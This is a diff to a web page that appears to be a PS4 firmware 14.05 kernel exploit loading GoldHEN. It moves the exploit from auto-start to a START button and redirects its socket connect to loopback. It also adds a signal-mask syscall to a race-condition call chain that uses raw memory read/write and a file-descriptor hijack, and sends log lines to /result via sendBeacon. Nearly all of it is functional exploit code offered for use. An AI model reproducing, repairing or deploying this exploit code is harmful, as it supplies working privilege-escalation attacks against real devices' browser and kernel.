@@ -32,7 +32,10 @@ body{font:13px/1.55 "Courier New",monospace;display:flex;flex-direction:column;o
 #bar.bad i{background:#f66}
 #bar.ok i{background:#fff}
 #foot{padding:10px 18px;border-top:1px solid #292929;background:#000;flex:0 0 auto;color:#777;font-size:11px;letter-spacing:1px}
-#b,#btn-hen,#payload-select,#btn-log{display:none!important}
+#b{display:block;width:100%;margin:12px 0 0;padding:16px 12px;background:#111;color:#fff;border:1px solid #555;border-radius:0;font:700 15px/1 "Courier New",monospace;letter-spacing:4px;cursor:pointer}
+#b:active{background:#fff;color:#000}
+#b.off,#b:disabled{opacity:.35;cursor:default}
+#btn-hen,#payload-select,#btn-log{display:none!important}
 #msg,#out{display:none!important}
 
 </style>
@@ -45,9 +48,9 @@ body{font:13px/1.55 "Courier New",monospace;display:flex;flex-direction:column;o
 </div>
 <div id="bar"><i id="fill"></i></div>
 <div id="log"></div>
-<div id="foot">© mansoor0x</div>
+<button id="b" type="button">START</button>
+<div id="foot">© mansoor0x · fix by xiBryan</div>
 <!-- Hidden compatibility controls: retained for the original script. -->
-<button id="b" type="button" aria-hidden="true" tabindex="-1">ROOT</button>
 <select id="payload-select" disabled><option value="goldhen" selected>GoldHEN</option></select>
 <button id="btn-hen" type="button" disabled>GOLDHEN</button>
 <a id="btn-log" href="results.log">LOG</a>
@@ -976,8 +979,11 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
-                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
+                  // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
+                  // fails immediately. The old target 192.168.0.111:1992 dropped SYNs on other
+                  // networks, making this blocking connect() hang the page for minutes after PARKS.
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
+                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -990,6 +996,8 @@ function run(){
                   await wr64only(P+0x28n, 0x100000n);
                   await wr64only(P+0x800n, 0x0000567800000000n);
                   await wr64only(P+0x808n, 0n);
+                  var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
+                  for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack");
                   var doRace=async function(idR,extraCalls,postCalls,waitMs,delayCalls,preCalls){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
@@ -1001,7 +1009,7 @@ function run(){
                       RW.write64(pr.a0,BigInt(pid)<<32n); RW.write64(pr.a0+8n,0n); RW.write64(pr.a0+0x10n,0n);
                       zR(pr.da,0x30); RW.write32(pr.da,1); RW.write32(pr.da+4n,pid);
                       RW.write32(pr.flg,0); RW.write32(pr.flg+4n,0);
-                      wBuildCalls(pr.rig,[{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
+                      wBuildCalls(pr.rig,[{num:340,args:[3n,SIGM,0n]},{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
                     }
                     sub1Setup();
                     wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F},{num:999,args:[],save:rig1.F+0x38n}],FLG2,0n,rig1.F+0x30n,0);
@@ -1739,8 +1747,7 @@ function run(){
 var __started=false;
 function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
 document.getElementById("b").onclick=__go;
-// Auto-start after the output panel is ready.
-window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:true});
+// Manual start: waits for the START button click.
 
 </script>
 <script>
@@ -1815,6 +1822,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
     } catch (e) {}
     var text = String(tag || "") + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
     addLine(text);
+    try { if (navigator.sendBeacon) navigator.sendBeacon("/result", text + "\n"); } catch (e) {}
     try { statusFor(String(tag || ""), detail); } catch (e) {}
     if (!sentDone && String(tag || "") === "X1408S-DONE") {
       sentDone = true;
@@ -1832,7 +1840,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   setSt("READY", "");
   addLine("MANSOOR0X  //  PS4 14.05  //  GoldHEN", "dim");
   addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
-  addLine("MANSOOR0X  automatic start enabled", "dim");
+  addLine("MANSOOR0X  press START to run", "dim");
 
   if (btn) {
     btn.addEventListener("click", function () {
@@ -1847,6 +1855,9 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   window.addEventListener("pagehide", function () {
     sendTail("PAGEHIDE");
   });
+  try {
+    if (/[?&]auto=1/.test(location.search || "")) setTimeout(function () { try { if (btn) btn.click(); } catch (e) {} }, 80);
+  } catch (e) {}
 })();
 </script>
 </body>
